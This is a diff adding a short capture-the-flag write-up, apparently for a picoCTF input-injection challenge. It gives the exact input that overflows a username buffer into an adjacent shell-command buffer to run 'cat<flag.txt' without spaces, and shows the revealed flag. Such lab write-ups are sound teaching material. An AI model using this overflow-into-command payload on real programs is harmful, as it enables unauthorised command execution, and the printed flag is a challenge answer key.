@@ -1,0 +1,7 @@
+Similar to InputInjection1, only trick is to execute a command without any spaces, as "scanf %s" is used for capturing input.
+
+username at 0x2588c2a0
+shell at 0x2588c2d0
+Enter username: ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvcat<flag.txt
+picoCTF{us3rn4m3_2_sh3ll_6538c392}Hello, ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvcat<flag.txt. Your shell is cat<flag.txt.
+
